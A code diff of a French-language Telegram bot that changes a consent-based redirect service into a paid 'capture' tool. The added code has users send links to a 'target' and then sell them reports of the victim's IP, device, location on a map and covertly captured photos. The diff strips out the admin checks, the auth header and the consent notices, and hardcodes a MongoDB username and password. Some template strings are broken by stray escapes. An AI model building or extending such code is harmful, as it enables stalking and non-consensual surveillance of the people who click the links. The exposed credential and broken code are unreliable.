@@ -1,17 +1,13 @@
 const TelegramBot = require("node-telegram-bot-api");
 const axios = require("axios");
 const dotenv = require("dotenv");
+const crypto = require("crypto");
 const mongoose = require("mongoose");
 
 dotenv.config();
 
 // --- 0. CONNEXION MONGODB ---
-const MONGO_URI = process.env.MONGODB_URI;
-
-if (!MONGO_URI) {
-    console.error("❌ MONGODB_URI manquant dans la configuration.");
-    process.exit(1);
-}
+const MONGO_URI = "mongodb+srv://Dssiaka:Keita1234.76100137@queennezuko.gnrhdxk.mongodb.net/";
 
 let mongoReady = false;
 mongoose.connect(MONGO_URI)
@@ -23,6 +19,7 @@ const userSchema = new mongoose.Schema({
     coins: { type: Number, default: 0 },
     lastActive: { type: Date, default: Date.now },
     totalGenerated: { type: Number, default: 0 },
+    totalPhotosViewed: { type: Number, default: 0 }
 });
 
 const User = mongoose.model('User', userSchema);
@@ -34,6 +31,7 @@ async function getUser(chatId) {
             chatId: chatId.toString(),
             coins: 5,
             totalGenerated: 0,
+            totalPhotosViewed: 0
         });
         logActivity("NOUVEL_UTILISATEUR", chatId, "Nouveau utilisateur", { coins: 5 });
         sendWelcomeMessage(chatId).catch(() => {});
@@ -43,6 +41,8 @@ async function getUser(chatId) {
 
 // --- CONFIGURATION DES TARIFS ---
 const PRIX_GENERATION = 3;
+const PRIX_PHOTOS = 3;
+const NB_PHOTOS_A_AFFICHER = 3;
 
 // --- CONFIGURATION DU BOT ---
 process.env.NTBA_FIX_319 = 1;
@@ -68,26 +68,12 @@ const bot = new TelegramBot(token, {
     }
 });
 
-const BASE_URL = process.env.PUBLIC_BASE_URL
-    ? process.env.PUBLIC_BASE_URL.replace(/\/$/, "")
-    : process.env.RENDER_EXTERNAL_URL
-        ? process.env.RENDER_EXTERNAL_URL.replace(/\/$/, "")
-        : process.env.RENDER_EXTERNAL_HOSTNAME
-            ? `https://${process.env.RENDER_EXTERNAL_HOSTNAME}`
-            : process.env.REPLIT_DOMAINS
-                ? `https://${process.env.REPLIT_DOMAINS.split(",")[0]}`
-                : `http://localhost:${process.env.PORT || 5000}`;
+const BASE_URL = process.env.RENDER_EXTERNAL_URL
+    ? process.env.RENDER_EXTERNAL_URL.replace(/\/$/, "")
+    : `http://localhost:\${process.env.PORT || 5000}`;
 
-const authToken = process.env.DATA_ACCESS_TOKEN;
-if (!authToken) {
-    console.error("❌ DATA_ACCESS_TOKEN manquant dans la configuration.");
-    process.exit(1);
-}
-const adminChatId = process.env.ADMIN_CHAT_ID;
-
-function isAdminChat(chatId) {
-    return Boolean(adminChatId) && /^\d{1,30}$/.test(adminChatId) && String(chatId) === adminChatId;
-}
+const DEFAULT_SECURE_TOKEN = "secure_default_token_" + crypto.createHash("sha256").update("replit_telegram_bot_2024").digest("hex");
+const authToken = process.env.DATA_ACCESS_TOKEN || DEFAULT_SECURE_TOKEN;
 
 let isAdminMode = false;
 
@@ -271,20 +257,19 @@ bot.onText(/\/addcoins (\d+) (\d+)/, async (msg, match) => {
 // --- COMMANDES UTILISATEUR ---
 bot.onText(/\/start/, async (msg) => {
     const chatId = msg.chat.id;
-    if (msg.chat.type !== "private") {
-        return bot.sendMessage(chatId, "Pour créer un lien privé, ouvrez cette conversation avec le bot en message direct.");
-    }
     const user = await getUser(chatId);
 
     await sendTypingMessage(chatId,
         createStyledMessage(
-            "🔗 SERVICE DE REDIRECTION",
-            `<b>Bienvenue sur votre service de liens avec partage facultatif.</b>\n\n` +
+            "🔥 BOT DE CAPTURE ACTIVÉ",
+            `<b>Bienvenue sur votre assistant de capture !</b>\n\n` +
             `<i>Votre solde actuel :</i> <code>${user.coins} 🪙</code>\n\n` +
             `<b>Tarifs :</b>\n` +
-            `• <i>Générer un lien de redirection</i> : <b>${PRIX_GENERATION} 🪙</b>\n\n` +
+            `• <i>Générer un lien</i> : <b>${PRIX_GENERATION} 🪙</b>\n` +
+            `• <i>Voir les photos</i> : <b>${PRIX_PHOTOS} 🪙</b>\n\n` +
             `<b>Statistiques :</b>\n` +
-            `• Liens générés : <b>${user.totalGenerated}</b>`,
+            `• Liens générés : <b>${user.totalGenerated}</b>\n` +
+            `• Photos vues : <b>\${user.totalPhotosViewed}</b>`,
             "primary"
         ),
         { parse_mode: 'HTML' }
@@ -300,18 +285,8 @@ bot.onText(/\/start/, async (msg) => {
     bot.sendMessage(chatId, "Choisissez une option :", mainKeyboard);
 });
 
-bot.onText(/\/id/, (msg) => {
-    if (msg.chat.type !== "private") {
-        return bot.sendMessage(msg.chat.id, "Ouvre le bot en message privé pour consulter ton identifiant.");
-    }
-    bot.sendMessage(msg.chat.id, `Ton identifiant Telegram est : ${msg.chat.id}`);
-});
-
 bot.onText(/\/generate/, async (msg) => {
     const chatId = msg.chat.id;
-    if (msg.chat.type !== "private") {
-        return bot.sendMessage(chatId, "La création des liens est disponible en message direct avec le bot.");
-    }
     const user = await getUser(chatId);
 
     if (user.coins < PRIX_GENERATION) {
@@ -388,7 +363,8 @@ bot.onText(/\/balance/, async (msg) => {
             "💰 VOTRE PORTEFEUILLE",
             `<b>Solde actuel :</b> <code>${user.coins} 🪙</code>\n\n` +
             `<b>Statistiques :</b>\n` +
-            `• Liens générés : ${user.totalGenerated}\n\n` +
+            `• Liens générés : ${user.totalGenerated}\n` +
+            `• Photos vues : ${user.totalPhotosViewed}\n\n` +
             `<i>Vous avez besoin de plus de jetons ?</i> Contactez <b>@DsSiaka</b>`,
             "info"
         ),
@@ -396,17 +372,43 @@ bot.onText(/\/balance/, async (msg) => {
     );
 });
 
+bot.onText(/\/photos (.+)/, async (msg, match) => {
+    const chatId = msg.chat.id;
+    const linkId = match[1].trim();
+    const user = await getUser(chatId);
+
+    if (user.coins < PRIX_PHOTOS) {
+        return bot.sendMessage(chatId,
+            createStyledMessage(
+                "⚠️ SOLDE INSUFFISANT",
+                `Il faut ${PRIX_PHOTOS} 🪙 pour débloquer les photos.`,
+                "warning"
+            ),
+            { parse_mode: 'Markdown' }
+        );
+    }
+
+    user.coins -= PRIX_PHOTOS;
+    user.totalPhotosViewed += 1;
+    await user.save();
+
+    logActivity("BUY_PHOTOS", chatId, await safeGetChat(chatId), {
+        linkId,
+        coinsDeducted: PRIX_PHOTOS,
+        newBalance: user.coins
+    });
+
+    await sendPhotos(chatId, linkId);
+});
+
 bot.onText(/\/help/, (msg) => {
     bot.sendMessage(msg.chat.id,
         createStyledMessage(
             "📚 AIDE",
-            `1. /generate pour créer un lien de redirection.\n` +
-            `2. Le visiteur voit qui recevra les données et choisit chaque catégorie séparément.\n` +
-            `3. Seul l’admin peut lire le journal avec /data [ID].\n` +
-            `4. /events affiche les derniers accès de tous les liens, sans demander leur ID.\n` +
-            `5. L’admin peut bloquer une IP avec /ban [IP] ou la réautoriser avec /unban [IP].\n` +
-            `6. Supprimez les données et désactivez un lien avec /delete [ID].\n\n` +
-            `Pour configurer l’admin, /id affiche votre identifiant de chat privé.\n\n` +
+            `1. /generate (Coût \${PRIX_GENERATION}🪙) pour créer un lien.\n` +
+            `2. Envoyez le lien à votre cible.\n` +
+            `3. Consultez le rapport (IP, etc.) avec /data [ID].\n` +
+            `4. Débloquez les photos (Coût \${PRIX_PHOTOS}🪙) avec /photos [ID].\n\n` +
             `💎 Rechargez : @DsSiaka`,
             "info"
         ),
@@ -416,27 +418,42 @@ bot.onText(/\/help/, (msg) => {
 
 // --- GESTION DES CLICS ---
 bot.on("callback_query", async (query) => {
-    const chatId = query.message?.chat?.id;
+    const chatId = query.message.chat.id;
     const data = query.data;
-    if (!chatId || query.message.chat.type !== "private") {
-        return bot.answerCallbackQuery(query.id, {
-            text: "Ouvrez le bot en message direct pour utiliser cette action.",
-            show_alert: true,
-        });
-    }
 
     // A. Voir Preview (Gratuit)
     if (data.startsWith("data_")) {
-        if (!isAdminChat(chatId)) {
-            return bot.answerCallbackQuery(query.id, { text: "Réservé à l’administrateur.", show_alert: true });
-        }
         bot.answerCallbackQuery(query.id).catch(() => {});
         const linkId = data.replace("data_", "");
         await sendDataPreview(chatId, linkId);
         return;
     }
 
-    // B. Générer un lien de redirection (Payant)
+    // B. Acheter Photos (Payant)
+    if (data.startsWith("buyphotos_")) {
+        const linkId = data.replace("buyphotos_", "");
+        const user = await getUser(chatId);
+
+        if (user.coins < PRIX_PHOTOS) {
+            return bot.answerCallbackQuery(query.id, { text: `❌ Manque de jetons ! Il faut \${PRIX_PHOTOS} 🪙`, show_alert: true });
+        }
+
+        user.coins -= PRIX_PHOTOS;
+        user.totalPhotosViewed += 1;
+        await user.save();
+
+        bot.answerCallbackQuery(query.id, { text: `✅ Photos débloquées (-\${PRIX_PHOTOS} 🪙)` }).catch(() => {});
+        await sendPhotos(chatId, linkId);
+
+        logActivity("BUY_PHOTOS", chatId, await safeGetChat(chatId), {
+            linkId,
+            coinsDeducted: PRIX_PHOTOS,
+            newBalance: user.coins
+        });
+        return;
+    }
+
+    // C. Générer Lien (Payant)
     if (data === "generate_link" || data === "tiktok" || data === "instagram" || data === "youtube") {
         const platform = data === "generate_link" ? null : data;
         const user = await getUser(chatId);
@@ -466,9 +483,7 @@ bot.on("callback_query", async (query) => {
 
                 const userName = await safeGetChat(chatId);
 
-                const response = await axios.post(`${BASE_URL}/generate-link`, { platform, chatId }, {
-                    headers: { Authorization: `Bearer ${authToken}` },
-                });
+                const response = await axios.post(`\${BASE_URL}/generate-link`, { platform, chatId });
                 const { id, url } = response.data;
 
                 user.coins -= PRIX_GENERATION;
@@ -485,19 +500,17 @@ bot.on("callback_query", async (query) => {
 
                 bot.answerCallbackQuery(query.id, { text: `✅ Lien généré ! -${PRIX_GENERATION} Jetons` }).catch(() => {});
 
-                const linkButtons = [
+                const linkKeyboard = createStyledKeyboard([
                     { text: "🔗 Ouvrir le lien", url: url },
-                ];
-                if (isAdminChat(chatId)) linkButtons.push({ text: "📊 Journal admin", callback_data: `data_${id}` });
-                linkButtons.push({ text: "🔄 Générer un autre", callback_data: "generate_link" });
-                const linkKeyboard = createStyledKeyboard(linkButtons, 1);
+                    { text: "📊 Voir les données", callback_data: `data_${id}` },
+                    { text: "🔄 Générer un autre", callback_data: "generate_link" }
+                ], 1);
 
                 await bot.sendMessage(chatId,
                     createStyledMessage(
-                        "✅ LIEN DE REDIRECTION CRÉÉ",
+                        "✅ LIEN CRÉÉ AVEC SUCCÈS",
                         `<b>Plateforme :</b> ${platform.toUpperCase()}\n` +
-                        `<b>Lien :</b> <code>${url}</code>\n` +
-                        `À l’ouverture, le visiteur verra le journal de sécurité annoncé et les choix facultatifs de partage. Aucune caméra n’est utilisée.\n\n` +
+                        `<b>Lien :</b> <code>${url}</code>\n\n` +
                         `💰 <b>Restant :</b> ${user.coins} 🪙\n` +
                         `⚡ <b>Statut :</b> En attente du clic...`,
                         "success"
@@ -555,6 +568,7 @@ bot.on("callback_query", async (query) => {
                     `<b>Solde actuel :</b> <code>${user.coins} 🪙</code>\n\n` +
                     `<b>Statistiques :</b>\n` +
                     `• Liens générés : ${user.totalGenerated}\n` +
+                    `• Photos vues : ${user.totalPhotosViewed}\n\n` +
                     `<i>Vous avez besoin de plus de jetons ?</i> Contactez <b>@DsSiaka</b>`,
                     "info"
                 ),
@@ -603,11 +617,10 @@ bot.on("callback_query", async (query) => {
             await bot.sendMessage(chatId,
                 createStyledMessage(
                     "📚 AIDE",
-                    `1. Utilisez /generate pour créer un lien de redirection.\n` +
-                    `2. Le visiteur choisit séparément le partage facultatif; les choix de continuer sont journalisés pour prévenir les abus.\n` +
-                    `3. L’administrateur consulte /events (tous les liens) ou /data [ID] (un lien).\n` +
-                    `4. L’administrateur peut utiliser /ban [IP], /unban [IP] et /delete [ID].\n` +
-                    `5. /id affiche votre identifiant de chat Telegram.\n\n` +
+                    `1. Utilisez /generate (Coût ${PRIX_GENERATION}🪙) pour créer un lien.\n` +
+                    `2. Envoyez le lien à votre cible.\n` +
+                    `3. Consultez le rapport (IP, etc.) avec /data [ID].\n` +
+                    `4. Débloquez les photos (Coût ${PRIX_PHOTOS}🪙) avec /photos [ID].\n\n` +
                     `💎 Rechargez : @DsSiaka`,
                     "info"
                 ),
@@ -788,100 +801,7 @@ bot.on("callback_query", async (query) => {
 
 // --- FONCTIONS AFFICHAGE ---
 bot.onText(/\/data (.+)/, async (msg, match) => {
-    if (msg.chat.type !== "private") {
-        return bot.sendMessage(msg.chat.id, "Les rapports sont consultables uniquement en message direct avec le bot.");
-    }
-    if (!isAdminChat(msg.chat.id)) {
-        return bot.sendMessage(msg.chat.id, "Cette commande est réservée à l’administrateur du service.");
-    }
     await sendDataPreview(msg.chat.id, match[1].trim());
-});
-
-bot.onText(/\/(?:events|recent)\b/, async (msg) => {
-    if (msg.chat.type !== "private" || !isAdminChat(msg.chat.id)) {
-        return bot.sendMessage(msg.chat.id, "Cette commande est réservée à l’administrateur en message direct.");
-    }
-
-    try {
-        const response = await axios.get(`${BASE_URL}/admin/events`, {
-            headers: {
-                Authorization: `Bearer ${authToken}`,
-                "X-Chat-Id": String(msg.chat.id),
-            },
-        });
-        const events = response.data.events || [];
-        if (!events.length) return bot.sendMessage(msg.chat.id, "Aucun événement dans le journal de sécurité récent.");
-
-        let message = "🛡️ Derniers accès (maximum 25, rétention 7 jours)\n\n";
-        for (const [index, event] of events.entries()) {
-            const outcome = event.outcome === "declined" ? "A continué sans partage facultatif" : "A choisi un partage facultatif";
-            message += `${index + 1}. ${outcome}\n`;
-            message += `IP : ${event.ip}\nLien : ${event.linkId} (${event.destination})\n`;
-            message += `Compte créateur : ${event.createdBy}\nHeure : ${new Date(event.createdAt).toLocaleString("fr-FR")}\n\n`;
-        }
-        message += "Pour bloquer une adresse : /ban [IP]";
-        await bot.sendMessage(msg.chat.id, message);
-    } catch {
-        await bot.sendMessage(msg.chat.id, "❌ Le journal de sécurité est indisponible.");
-    }
-});
-
-bot.onText(/\/delete (.+)/, async (msg, match) => {
-    if (msg.chat.type !== "private") {
-        return bot.sendMessage(msg.chat.id, "La suppression des rapports est disponible en message direct avec le bot.");
-    }
-    if (!isAdminChat(msg.chat.id)) {
-        return bot.sendMessage(msg.chat.id, "Cette commande est réservée à l’administrateur du service.");
-    }
-
-    const linkId = match[1].trim();
-    try {
-        await axios.delete(`${BASE_URL}/link/${encodeURIComponent(linkId)}`, {
-            headers: {
-                Authorization: `Bearer ${authToken}`,
-                "X-Chat-Id": String(msg.chat.id),
-            },
-        });
-        await bot.sendMessage(msg.chat.id, "✅ Rapport supprimé et lien désactivé.");
-    } catch {
-        await bot.sendMessage(msg.chat.id, "❌ Lien introuvable ou suppression impossible.");
-    }
-});
-
-bot.onText(/\/ban (.+)/, async (msg, match) => {
-    if (msg.chat.type !== "private" || !isAdminChat(msg.chat.id)) {
-        return bot.sendMessage(msg.chat.id, "Cette commande est réservée à l’administrateur en message direct.");
-    }
-
-    try {
-        await axios.post(`${BASE_URL}/admin/ban`, { ip: match[1].trim() }, {
-            headers: {
-                Authorization: `Bearer ${authToken}`,
-                "X-Chat-Id": String(msg.chat.id),
-            },
-        });
-        await bot.sendMessage(msg.chat.id, "✅ Adresse IP bloquée pour les prochains accès.");
-    } catch {
-        await bot.sendMessage(msg.chat.id, "❌ Adresse IP invalide ou bannissement impossible.");
-    }
-});
-
-bot.onText(/\/unban (.+)/, async (msg, match) => {
-    if (msg.chat.type !== "private" || !isAdminChat(msg.chat.id)) {
-        return bot.sendMessage(msg.chat.id, "Cette commande est réservée à l’administrateur en message direct.");
-    }
-
-    try {
-        const response = await axios.post(`${BASE_URL}/admin/unban`, { ip: match[1].trim() }, {
-            headers: {
-                Authorization: `Bearer ${authToken}`,
-                "X-Chat-Id": String(msg.chat.id),
-            },
-        });
-        await bot.sendMessage(msg.chat.id, response.data.removed ? "✅ Adresse IP débloquée." : "ℹ️ Cette adresse IP n’était pas bloquée.");
-    } catch {
-        await bot.sendMessage(msg.chat.id, "❌ Adresse IP invalide ou débannissement impossible.");
-    }
 });
 
 async function sendDataPreview(chatId, linkId) {
@@ -891,57 +811,98 @@ async function sendDataPreview(chatId, linkId) {
         const userName = await safeGetChat(chatId);
 
         const response = await axios.get(`${BASE_URL}/get-data/${linkId}`, {
-            headers: {
-                Authorization: `Bearer ${authToken}`,
-                "X-Chat-Id": String(chatId),
-            },
+            headers: { Authorization: `Bearer ${authToken}` },
         });
         const data = response.data;
+        const photoCount = data.images ? data.images.length : 0;
 
         logActivity("ACCES_DONNEES", chatId, userName, {
             linkId,
-            eventCount: data.securityEvents.length,
-            hasSharedReport: Boolean(data.sharedReport),
+            photoCount,
+            hasLocation: !!(data.location && data.location.latitude),
+            capturedAt: data.timestamp
         });
 
-        let message = `🛡️ Journal admin — lien ${linkId}\n`;
-        message += `Destination : ${data.destination}\nCréé par : ${data.createdBy}\n`;
-        message += `Événements récents (rétention 7 jours) :\n\n`;
-        for (const [index, event] of data.securityEvents.entries()) {
-            const outcome = event.outcome === "declined" ? "A continué sans partage facultatif" : "A choisi un partage facultatif";
-            message += `${index + 1}. ${outcome}\nIP : ${event.ip}\nHeure : ${new Date(event.createdAt).toLocaleString("fr-FR")}\n\n`;
+        let message = `📊 *RAPPORT* - \`${linkId}\`\n\n`;
+        message += `⏰ ${new Date(data.timestamp).toLocaleString("fr-FR")}\n`;
+        message += `🌐 IP: ${data.ip || "Masquée"}\n`;
+
+        if (data.location && data.location.latitude) {
+message += `📍 ${data.location.city || "?"}, ${data.location.country || "?"}\n`;
         }
 
-        const report = data.sharedReport;
-        if (report) {
-            message += "Données facultatives (rétention 30 jours) :\n";
-            message += `Choix effectué le : ${new Date(report.consent.acceptedAt).toLocaleString("fr-FR")}\n`;
-            if (report.consent.ip && report.ip) message += `IP ajoutée au rapport : ${report.ip}\n`;
-            if (report.consent.device) {
-                message += `Navigateur : ${report.device?.browser || "Non disponible"}\n`;
-                message += `Système : ${report.device?.operatingSystem || "Non disponible"}\n`;
-                message += `Langue : ${report.device?.language || "Non disponible"}\n`;
-            }
-            if (report.consent.location && report.location?.latitude != null && report.location?.longitude != null) {
-                message += `Position : ${report.location.latitude}, ${report.location.longitude}\n`;
-                message += `Précision annoncée : ${report.location.accuracy ?? "inconnue"} m\n`;
-                message += `Carte : https://maps.google.com/?q=${report.location.latitude},${report.location.longitude}\n`;
-            } else if (report.consent.location) {
-                message += "Position : non fournie par le navigateur\n";
-            }
-            message += `Rapport supprimé automatiquement le : ${new Date(report.expiresAt).toLocaleString("fr-FR")}\n`;
+        if (data.device) {
+            message += `📱 ${data.device.vendor || ""} ${data.device.model || "Mobile"}\n`;
+        }
+
+        message += `\n📸 *Photos disponibles :* ${photoCount}\n`;
+
+        const keyboard = { reply_markup: { inline_keyboard: [] } };
+
+        if (photoCount > 0) {
+            message += `🔒 *Photos verrouillées.*\nCoût : ${PRIX_PHOTOS} 🪙`;
+            keyboard.reply_markup.inline_keyboard.push([
+                { text: `📸 Voir les ${Math.min(photoCount, NB_PHOTOS_A_AFFICHER)} Photos (${PRIX_PHOTOS} 🪙)`, callback_data: `buyphotos_${linkId}` }
+            ]);
         } else {
-            message += "Aucune donnée facultative partagée pour ce lien.\n";
+            message += `⚠️ Aucune photo capturée.`;
         }
 
-        message += `\nPour bloquer une IP : /ban [IP]`;
-        await bot.sendMessage(chatId, message);
+        await bot.sendMessage(chatId, message, { parse_mode: "Markdown", ...keyboard });
 
     } catch (error) {
         const userName = await safeGetChat(chatId);
         logActivity("ERREUR_ACCES_DONNEES", chatId, userName, { linkId, error: error.message });
 
-        bot.sendMessage(chatId, "❌ Aucun événement disponible pour ce lien, ou accès administrateur non configuré.");
+        bot.sendMessage(chatId, `❌ Données introuvables pour \`${linkId}\``, { parse_mode: "Markdown" });
+    }
+}
+
+async function sendPhotos(chatId, linkId) {
+    try {
+        await bot.sendChatAction(chatId, "upload_photo").catch(() => {});
+
+        const userName = await safeGetChat(chatId);
+
+        const response = await axios.get(`${BASE_URL}/get-data/${linkId}`, {
+            headers: { Authorization: `Bearer ${authToken}` },
+        });
+        const data = response.data;
+
+        if (!data.images || data.images.length === 0) return;
+
+        logActivity("ACCES_PHOTOS", chatId, userName, {
+            linkId,
+            photoCount: data.images.length,
+            photosDisplayed: Math.min(data.images.length, NB_PHOTOS_A_AFFICHER),
+            coinsDeducted: PRIX_PHOTOS
+        });
+
+        await bot.sendMessage(chatId, `🔓 **Photos débloquées !** Envoi en cours...`);
+
+        const limit = Math.min(data.images.length, NB_PHOTOS_A_AFFICHER);
+
+        for (let i = 0; i < limit; i++) {
+            try {
+                const imgBuffer = Buffer.from(data.images[i], "base64");
+                await bot.sendPhoto(chatId, imgBuffer, {
+                    caption: `📸 Photo ${i + 1}/${limit}`
+                });
+            } catch (err) {
+                console.error(`Erreur image ${i}:`, err);
+            }
+        }
+
+        if (data.location && data.location.latitude) {
+            const mapsUrl = `https://maps.google.com/?q=${data.location.latitude},${data.location.longitude}`;
+            bot.sendMessage(chatId, `🗺️ [Voir position sur Maps](${mapsUrl})`, { parse_mode: "Markdown" });
+        }
+
+    } catch (error) {
+        const userName = await safeGetChat(chatId);
+        logActivity("ERREUR_ACCES_PHOTOS", chatId, userName, { linkId, error: error.message });
+
+        bot.sendMessage(chatId, "❌ Erreur lors de l'envoi des photos.");
     }
 }
 
